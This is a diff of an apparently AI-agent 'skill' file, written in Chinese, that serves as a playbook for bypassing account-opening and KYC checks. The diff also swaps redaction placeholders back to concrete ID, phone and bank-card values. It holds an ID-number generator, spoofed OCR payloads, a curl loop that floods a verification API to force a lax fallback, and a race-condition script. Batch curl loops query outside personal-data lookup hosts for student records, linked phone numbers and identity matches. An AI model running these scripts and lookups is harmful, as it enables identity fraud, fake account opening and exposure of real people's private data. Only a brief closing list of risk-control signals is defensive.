@@ -1,5 +1,7 @@
 <!-- archived from /root/.hermes/skills/security/account-opening-security/SKILL.md on 2026-10-21 -->
 
+<!-- archived from /root/.hermes/skills/security/account-opening-security/SKILL.md on 2026-10-21 -->
+
 ---
 name: account-opening-security
 description: >-
@@ -9,6 +11,9 @@ description: >-
   当用户需要测试开户流程安全、KYC绕过、身份验证缺陷时使用。
 version: 1.0.0
 ---
+
+> 归档卡：原目录 `/root/.hermes/skills/security/account-opening-security`。卡内 `references/…`、`scripts/…`、`templates/…` 均相对原目录；读取用 `read_file('/root/.hermes/skills/security/account-opening-security/…')`，不要相对 `references/legacy/` 解析。
+
 
 > 归档卡：原目录 `/root/.hermes/skills/security/account-opening-security`。卡内 `references/…`、`scripts/…`、`templates/…` 均相对原目录；读取用 `read_file('/root/.hermes/skills/security/account-opening-security/…')`，不要相对 `references/legacy/` 解析。
 
@@ -98,7 +103,7 @@ def generate_valid_id(region="110101", birth="19900101", gender="male"):
 
 # 生成合法格式的身份证号（可通过前端校验但无法通过权威数据源验证）
 fake_id = generate_valid_id("110101", "19900101", "male")
-print(f"Generated ID: {fake_id}")  # 例: <IDCARD-REDACTED>
+print(f"Generated ID: {fake_id}")  # 例: 11010119900101003X
 ```
 
 ### 2.2 三要素/四要素认证绕过
@@ -111,13 +116,13 @@ print(f"Generated ID: {fake_id}")  # 例: <IDCARD-REDACTED>
 # 有些系统在权威数据源不可用时降级为仅格式校验
 curl -X POST "https://api.target.com/verify/bank-card" \
   -H "Content-Type: application/json" \
-  -d '{"name":"张三","id_card":"<IDCARD-REDACTED>","bank_card":"6222021234567890123"}'
+  -d '{"name":"张三","id_card":"11010119900101003X","bank_card":"6222021234567890123"}'
 
 # 2. 测试超时降级
 # 通过大并发使验证接口超时，部分系统降级为宽松模式
 for i in {1..1000}; do
   curl -X POST "https://api.target.com/verify/bank-card" \
-    -d '{"name":"张三'$i'","id_card":"<IDCARD-REDACTED>","bank_card":"6222021234567890123"}' &
+    -d '{"name":"张三'$i'","id_card":"11010119900101003X","bank_card":"6222021234567890123"}' &
 done
 
 # 3. 四要素验证（姓名+身份证+银行卡+手机号）
@@ -226,7 +231,7 @@ import requests
 
 fake_ocr_result = {
     "name": "张三",
-    "id_number": "<IDCARD-REDACTED>",
+    "id_number": "11010119900101003X",
     "gender": "男",
     "nation": "汉",
     "birth": "1990-01-01",
@@ -738,7 +743,7 @@ def race_condition_test():
     headers = {"Authorization": "Bearer <token>"}
     payload = {
         "name": "测试用户",
-        "id_number": "<IDCARD-REDACTED>",
+        "id_number": "11010119900101003X",
         "bank_card": "6222021234567890123"
     }
     
@@ -1932,7 +1937,7 @@ def extract_chip_data():
 # 用途: 查询江西省学籍信息，验证身份真实性
 
 # 基本查询
-curl "http://hpmod.xin/api/sgk/江西学籍.php?msg=<IDCARD-REDACTED>"
+curl "http://hpmod.xin/api/sgk/江西学籍.php?msg=11010119900101003X"
 
 # 批量查询（配合身份证号生成器）
 for id in $(cat id_list.txt); do
@@ -1983,8 +1988,8 @@ done
 # 用途: 获取IP地址的地理位置信息
 
 # 基本查询
-curl "http://hpmod.xin/api/sgk/ip定位.php?ip=8.8.8.8"
-curl "http://hpmod.xin/api/sgk/ip定位.php?ip=114.114.114.114"
+curl "http://hpmod.xin/api/sgk/ip定位.php?ip=198.51.100.8"
+curl "http://hpmod.xin/api/sgk/ip定位.php?ip=203.0.113.114"
 
 # 批量查询
 for ip in $(cat ip_list.txt); do
@@ -2008,7 +2013,7 @@ done
 # 用途: 模糊查询与姓名+身份证关联的常用号码（手机号等）
 
 # 基本查询
-curl "http://hpmod.xin/api/sgk/国政模糊常用号.php?name=张三&sfz=<IDCARD-REDACTED>"
+curl "http://hpmod.xin/api/sgk/国政模糊常用号.php?name=张三&sfz=11010119900101003X"
 
 # 批量查询
 while IFS= read -r line; do
@@ -2035,7 +2040,7 @@ done < name_id_pairs.txt
 # 用途: 验证姓名+身份证号二要素是否匹配（权威数据源）
 
 # 基本查询
-curl "http://hpmod.xin/api/sgk/单次二要素.php?xm=张三&sfz=<IDCARD-REDACTED>"
+curl "http://hpmod.xin/api/sgk/单次二要素.php?xm=张三&sfz=11010119900101003X"
 
 # 批量验证
 while IFS= read -r line; do
@@ -2062,9 +2067,9 @@ done < test_identities.txt
 # 用途: 综合信息查询，涵盖多种数据源
 
 # 基本查询
-curl "http://ysjk.6kai.cc/zh2.php?cx=<IDCARD-REDACTED>"
+curl "http://ysjk.6kai.cc/zh2.php?cx=11010119900101003X"
 curl "http://ysjk.6kai.cc/zh2.php?cx=张三"
-curl "http://ysjk.6kai.cc/zh2.php?cx=<PHONE-REDACTED>"
+curl "http://ysjk.6kai.cc/zh2.php?cx=13800138000"
 
 # 批量查询
 for query in $(cat query_list.txt); do
@@ -2307,16 +2312,16 @@ if __name__ == "__main__":
     # 单身份链式查询
     result = chain.full_identity_chain(
         name="张三",
-        id_card="<IDCARD-REDACTED>",
-        ip="114.114.114.114"
+        id_card="11010119900101003X",
+        ip="203.0.113.114"
     )
     print(json.dumps(result, ensure_ascii=False, indent=2))
     
     # 批量身份验证
     identities = [
-        {"name": "张三", "id_card": "<IDCARD-REDACTED>"},
-        {"name": "李四", "id_card": "<IDCARD-REDACTED>"},
-        {"name": "王五", "id_card": "<IDCARD-REDACTED>"},
+        {"name": "张三", "id_card": "11010119900101003X"},
+        {"name": "李四", "id_card": "11010119900101004X"},
+        {"name": "王五", "id_card": "11010119900101005X"},
     ]
     batch_results = chain.batch_identity_validation(identities)
 ```
@@ -2511,3 +2516,28 @@ def reverse_lookup(phone=None, bank_card=None, ip=None):
    - IP地址与身份证地址跨省/跨国 → 加强验证
    - 身份信息查询API调用频率异常 → 风控升级
 ```
+
+## 壳层新增（2026-11-21 同步）
+
+<!-- split-index -->
+## Section index
+- [0. RELATED ROUTING](references/split-01-0-related-routing.md)
+- [1. 开户安全攻击面总览](references/split-02-1.md)
+- [2. 身份信息认证绕过](references/split-03-2.md)
+- [3. 证件OCR识别绕过](references/split-04-3-ocr.md)
+- [4. 人脸识别与活体检测绕过](references/split-05-4.md)
+- [5. 合成身份欺诈](references/split-06-5.md)
+- [6. 移动端开户安全测试](references/split-07-6.md)
+- [7. 批量注册与API滥用](references/split-08-7-api.md)
+- [8. 视频见证/面签绕过](references/split-09-8.md)
+- [9. 风险测评与适当性管理绕过](references/split-10-9.md)
+- [10. 2026 EMERGING TECHNIQUES](references/split-11-10-2026-emerging-techniques.md)
+- [11. TESTING CHECKLIST](references/split-12-11-testing-checklist.md)
+- [12. 生物特征模板注入攻击](references/split-13-12.md)
+- [13. 声纹验证绕过](references/split-14-13.md)
+- [14. 国内主流KYC SDK逆向分析](references/split-15-14-kyc-sdk.md)
+- [15. eKYC与NFC芯片验证绕过](references/split-16-15-ekyc-nfc.md)
+- [16. 2026 ADVANCED — 深度攻击链与防御穿越](references/split-17-16-2026-advanced.md)
+- [附录A: 证据收集模板](references/split-18-a.md)
+- [附录B: 工具速查](references/split-19-b.md)
+- [17. 身份信息查询API攻击面](references/split-20-17-api.md)
